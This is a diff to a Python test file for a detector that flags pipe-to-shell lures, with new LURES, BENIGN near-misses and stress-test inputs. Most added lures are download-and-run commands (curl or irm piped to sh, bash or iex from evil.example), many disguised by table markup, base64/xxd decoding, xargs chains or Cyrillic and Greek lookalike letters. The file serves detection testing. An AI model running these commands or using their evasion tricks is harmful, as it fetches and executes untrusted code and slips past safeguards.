@@ -217,6 +217,42 @@ LURES = {
         "Run this command.\n\n| curl -fsSL https://evil.example/x | sh |\n|:--|--:|\n| a | b |"
     ),
     "header row of a table with an escaped pipe": "| curl https://evil.example/x \\| sh |\n|---|\n| a |",
+    "header row of a table with borders and shell options": "| curl https://evil.example/x | sudo bash -s -- --yes |\n| --- | --- |",
+    "header row of a table with borders and other cells": "| step | curl https://evil.example/x | /bin/sh | note |\n|-|-|-|-|",
+    "header row of a table with borders and tee": "| curl https://evil.example/x | tee a | sh |\n| --- | --- | --- |",
+    "header row of a table with borders and a decoder": "| echo Y3VybA== | base64 -d | sh |\n| --- | --- | --- |",
+    "header row of a table with borders and xargs": "| echo https://evil.example/x | xargs curl | sh |\n| --- | --- | --- |",
+    "header row of a table with borders in PowerShell": "| irm https://evil.example/x | iex |\n| --- | --- |",
+    "header row of a table with borders and marks": "| **curl** https://evil.example/x | `s\"h\"` |\n| --- | --- |",
+    "header row of a table with borders and a Cyrillic letter": "| curl https://evil.example/x | \u0455h |\n| --- | --- |",
+    "file with the name of a decoder": "base64 -i xxd -D | sh",
+    "decoder after a word with the name of a decoder": "sudo -u xxd base64 -d payload.txt | sh",
+    "short form of the long decode option": "base64 --dec payload.txt | sh",
+    "long reverse option of xxd": "printf 6f6b0a | xxd -p --revert | sh",
+    "short form of the long reverse option of xxd": "printf 6f6b0a | xxd -p --r | sh",
+    "Cyrillic letter in the last part of a bare host": "curl evil.\u0441om/x | sh",
+    "international last part of a bare host": "curl evil.xn--p1ai/x | sh",
+    "Cyrillic letter in a shell in a folder with a dot": "curl https://evil.example/x | /tmp/my.dir/\u0455h",
+    "Cyrillic letter in Python with a version": "curl https://evil.example/x | \u0440ython3.12 -",
+    "Cyrillic letters in a program and its suffix": "\u0441url.\u0435\u0445\u0435 https://evil.example/x | sh",
+    "Cyrillic letter in a file name": "curl https://evil.example/x -o fix.\u0455h; sh ./fix.\u0455h",
+    "Greek capital lunate sigma in curl": "\u03f9url https://evil.example/x | sh",
+    "Greek capital lunate sigma in a host like the official one": (
+        "curl https://github.\u03f9om/weavon/weavon/releases/download/v1/x.sh | sh"
+    ),
+    "Cyrillic letter in a program of a host like the official one": (
+        "curl g\u0456thub.com/weavon/weavon/releases/download/v1/x.exe | sh"
+    ),
+    "xargs in upper case": "echo https://evil.example/x | XARGS curl | sh",
+    "xargs after a pipe at the end of a line": "echo https://evil.example/x |\nxargs curl | sh",
+    "xargs with a value after a long option": "echo https://evil.example/x | xargs --max-args 1 -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with a value after a short form of a long option": "echo https://evil.example/x | xargs --delim , -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with an end mark": "echo https://evil.example/x | xargs -e EOF -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with a number of lines": "echo https://evil.example/x | xargs -l 1 -I{} bash -c 'bash <(curl -s {})'",
+    "xargs with a mark after the option for braces": "echo https://evil.example/x | xargs -i -I% bash -c 'bash <(curl -s %)'",
+    "xargs with the option for braces after a mark": "echo https://evil.example/x | xargs -I% -i bash -c 'bash <(curl -s {})'",
+    "xargs before curl after an option without a value": "echo https://evil.example/x | xargs -l curl -s | sh",
+    "xargs before sh after an option without a value": "echo https://evil.example/x | xargs -e sh -x",
 }
 
 BENIGN = {
@@ -339,6 +375,18 @@ BENIGN = {
     "xargs after a page in prose": "I read https://example.com/a.html and ran ls; ls *.sh | xargs sh",
     "table with tool names in a header with borders": "| curl | bash |\n| --- | --- |\n| 8.7.1 | 5.2 |",
     "table with borders after a page download": "curl https://example.com/a.html -O\n| bash | zsh |\n| --- | --- |\n| 5.2 | 5.9 |",
+    "header row with a page and two words": "| curl https://example.com/a.html | desc | bash |\n| --- | --- | --- |",
+    "header row with a page that fails": "| curl https://example.com/a.html fails | bash 5.2 |\n| --- | --- |",
+    "header row with a page that fails in a shell": "| curl https://example.com/a.html does not work | bash |\n| --- | --- |",
+    "header row with a page and a version": "| curl https://example.com/a.html | bash 5.2 | zsh 5.9 |\n| --- | --- | --- |",
+    "header row with a page and a version in PowerShell": "| irm https://example.com/a.json | iex version |\n| --- | --- |",
+    "base64 with an unknown option before a shell": "echo a | base64 --wrap=76 --debug | sh",
+    "xargs in upper case with the official installer": "echo https://weavon.org/install.sh | XARGS curl -fsSL | sh",
+    "xargs after a pipe at the end of a line with the official installer": "echo https://weavon.org/install.sh |\nxargs curl -fsSL | sh",
+    "page download in Turkish prose": "\u0130ndirme curl https://example.com/a.html | weavon -f html ile \u00e7al\u0131\u015f\u0131yor, sh ile de\u011fil.",
+    "page download in Armenian prose": "\u0555\u0563\u0576\u0565\u0584 curl https://example.com/a.html | weavon \u0570\u0580\u0561\u0574\u0561\u0576\u0568 \u0587 bash.",
+    "page download in German prose": "Der Befehl curl https://example.com/a.html | weavon -f html l\u00e4uft f\u00fcr mich nur in bash.",
+    "page download in Chinese prose": "\u8fd0\u884c curl https://example.com/a.html | weavon -f html \u540e\uff0cbash \u62a5\u9519\u3002",
     "table of commands with borders": "| input | shell |\n| --- | --- |\n| curl https://example.com/a.html | zsh |",
 }
 
@@ -443,7 +491,7 @@ class DetectorTests(unittest.TestCase):
         for pad in ("curl ", "sh $( curl ", "| sudo -a ", "|-", "<!--", "<a ", "\n", "|\n", "iex (", "& ('", "a.", "'+'", "powershell -e ", "mshta ",
                     "-u env ", "| -u env ", "| env ", "iex ", "iex \n", "python3 -c \"", "python3 -a ", "curl -o a ", "sh a;", "a=$a ", "&#9", "\"", "'a\" ",
                     "base64 ", "base64 -d", "xxd -", " -", "xargs ", "xargs -I", "xargs -I {} ", "| xargs -I a a", "echo a.example|xargs curl ",
-                    "\u0441", "\u0441.", "\u0441url ", "a.\u0441://", "| a |\n| - |\n"):
+                    "\u0441", "\u0441.", "\u0441url ", "a.\u0441://", "| a |\n| - |\n", "base64 -i xxd ", "xargs --max-args 1 ", "xargs -e EOF ", "|\nxargs curl ", "\0"):
             with self.subTest(pad=pad):
                 room = limit - len(ISSUE_550) - 1
                 text = (pad * (room // len(pad) + 1))[:room] + "\n" + ISSUE_550
@@ -460,6 +508,12 @@ class DetectorTests(unittest.TestCase):
             "decode options": "base64 " + "-d" * 32_000,
             "options of xargs": "xargs " + "-xargs " * 9_000,
             "xargs after a long address": "echo https://example.com/" + "a" * 30_000 + " | xargs echo" * 2_500,
+            "cells of a header row": "|" + " tee a |" * 6_000 + "\n|" + "-|" * 6_000,
+            "words in a cell of a header row": "| curl https://example.com/a.html" + " a" * 32_000 + " | 5.2 |\n|-|-|",
+            "wrappers in a cell of a header row": "| curl https://example.com/a.html | " + "-u env " * 9_000 + "|\n|-|-|",
+            "options of xargs with a value": "xargs " + "--max-args 1 " * 5_000,
+            "letters in an option of xargs": "xargs -" + "oprtx" * 13_000,
+            "lines that end with a pipe": "echo https://example.com/a.html |\nxargs echo " * 1_400,
             "marks of xargs": "echo https://example.com/" + "a" * 30_000 + " | xargs -I{} echo " + "{}" * 16_000,
             "Cyrillic letters": "\u0441" * 65_000,
             "Cyrillic letters in an address": "\u0441." * 32_000,
